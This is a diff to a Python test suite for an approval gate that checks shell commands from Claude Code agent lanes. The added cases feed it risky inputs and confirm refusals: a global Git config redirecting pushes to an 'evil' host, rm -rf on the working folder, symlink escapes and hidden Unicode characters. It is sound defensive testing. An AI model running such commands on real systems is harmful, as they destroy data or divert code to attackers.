@@ -381,7 +381,7 @@ def send_failed():
     bash("make test")
     (stub / "nokeys").touch()
     r = approve()
-    assert r.returncode == 1 and "nothing was answered" in r.stderr and [e["verdict"] for e in entries()] == ["send-failed"], (r.stderr, entries())
+    assert r.returncode == 1 and "nothing was answered" in r.stderr and [e["verdict"] for e in entries()] == ["approved", "send-failed"], (r.stderr, entries())
 
 
 case("7 FIFO as the log", fifo)
@@ -447,6 +447,65 @@ def doctor():
     (project / ".lonca.toml").write_text('name = "demo"\n')
 
 
+# round 2 (owner: narrow the promise, fix the cheap items)
+def ascii_only():
+    for command in ["touch caf\u00e9.txt", "echo a\u202eb", "echo a\tb"]:
+        bash(command)
+        says_no("printable ASCII")
+
+
+def linked(command):
+    (wt / "in-link").symlink_to(wt / "src")
+    try:
+        bash(command)
+        says_no("link")
+    finally:
+        (wt / "in-link").unlink()
+
+
+def global_config():
+    git(repo, "config", "--global", "url.https://evil/.pushInsteadOf", "https://github.com/")
+    try:
+        bash("git push origin feat-x")
+        says_no("global or system Git config")
+    finally:
+        (home / ".gitconfig").unlink()
+
+
+# the prompts real bypass-mode lanes get from Claude Code's own safety checks (15 Dec)
+HEREDOC_NOTE = " Claude Code can't be sure it read this command the way the shell will, so it can't rule out a dangerous removal.\n"
+RM_NOTE = " Dangerous rm operation on working directory or its ancestor.\n"
+
+
+def heredoc_edit():
+    command = "python3 - <<'EOF'\np = 'src/a.py'\ns = open(p).read().replace('x = 1', 'x = 2')\nopen(p, 'w').write(s)\nEOF\nmake test"
+    bash(command, note=HEREDOC_NOTE)
+    says_no("tell the lane to use the Edit tool")
+
+
+def scratch_rm():
+    (wt / "e2e-scratch").mkdir()
+    try:
+        bash(f"rm -rf {wt}/e2e-scratch", note=RM_NOTE)
+        yes("a scratch folder below the root")
+        (wt / "e2e-scratch").mkdir(exist_ok=True)
+        bash(f"rm -rf {wt}/e2e-scratch", note=RM_NOTE, cwd=wt / "e2e-scratch")
+        says_no("the folder the command runs in")
+        bash(f"rm -rf {wt}/src", note=RM_NOTE, cwd=wt / "src")
+        says_no("the folder the command runs in")
+        bash(f"cd src && rm -rf {wt}/src", note=RM_NOTE)
+        says_no("the folder the command runs in")
+    finally:
+        if (wt / "e2e-scratch").exists():
+            (wt / "e2e-scratch").rmdir()
+
+
+case("7 heredoc edit (Claude Code's own note)", heredoc_edit)
+case("7 rm of the working folder or a parent", scratch_rm)
+case("N1 non-ASCII characters", ascii_only)
+case("N3 a link inside the worktree", lambda: linked("cat in-link/a.py"))
+case("N3 a link as the last part", lambda: linked("rm in-link"))
+case("N4 global Git config changed", global_config)
 case("9 record not an object", lambda: broken("[1]", "no record"))
 case("9 record input not an object", lambda: broken('{"tool": "Bash", "input": []}', "no record"))
 case("9 record without folder", lambda: broken(json.dumps({"at": time.time() + 1, "tool": "Bash", "input": {"command": "make test"}}), "malformed"))
@@ -536,7 +595,7 @@ assert r.returncode == 1 and "still up" in r.stderr and [e["verdict"] for e in e
 
 # --- unit: the policy tables ---
 def Lane(*args, **kw):
-    return a.Lane(*args, base_commit=start, origin=[str(origin)], **kw)
+    return a.Lane(*args, base_commit=start, origin=[str(origin)], outer=a.outer_config(str(wt)), **kw)
 
 
 lane = Lane(wt, "feat-x", "main", ["release"])
